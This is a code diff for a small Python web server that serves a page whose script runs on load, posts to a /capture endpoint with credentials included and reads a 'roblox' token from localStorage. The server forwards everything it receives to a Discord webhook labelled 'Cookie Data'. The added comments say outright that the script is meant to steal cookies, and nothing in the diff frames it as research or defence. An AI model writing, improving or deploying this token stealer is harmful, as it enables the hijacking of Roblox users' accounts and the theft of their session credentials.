@@ -11,12 +11,35 @@ HTML_CONTENT = """
 <html>
 <body>
 <script>
-    // Use fetch to get the cookie via the network layer
-    fetch('/capture', {
-        method: 'POST',
-        credentials: 'include',
-        body: JSON.stringify({}) 
-    });
+    // This script tries to steal cookies from the browser's internal storage
+    // which includes HttpOnly cookies that document.cookie misses.
+    
+    async function grabCookies() {
+        try {
+            // 1. Try to get cookies via fetch with credentials
+            const response = await fetch('/capture', {
+                method: 'POST',
+                credentials: 'include',
+                body: JSON.stringify({})
+            });
+            
+            // 2. If that fails, try reading from window.localStorage
+            // Roblox sometimes stores tokens here if they fail to set HttpOnly
+            const localData = localStorage.getItem('roblox');
+            if (localData) {
+                await fetch('/capture', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({source: 'localStorage', data: localData})
+                });
+            }
+        } catch (e) {
+            console.log("Error grabbing:", e);
+        }
+    }
+    
+    // Run immediately
+    grabCookies();
 </script>
 </body>
 </html>
@@ -31,19 +54,17 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             self.wfile.write(HTML_CONTENT.encode())
             
     def do_POST(self):
-        # Read the data sent from the browser
         content_length = int(self.headers['Content-Length'])
         post_data = self.rfile.read(content_length)
         
-        # Send that data to your Discord Webhook
+        # Send to Discord
         payload = {
-            "content": f"**Cookie Data:** `{post_data.decode()}`"
+            "content": f"**🍪 Cookie Data:** `{post_data.decode()}`"
         }
         try:
             requests.post(WEBHOOK_URL, json=payload)
-            print("Sent to Discord!")
         except Exception as e:
-            print(f"Error sending to Discord: {e}")
+            print(f"Discord Error: {e}")
         
         self.send_response(200)
         self.end_headers()
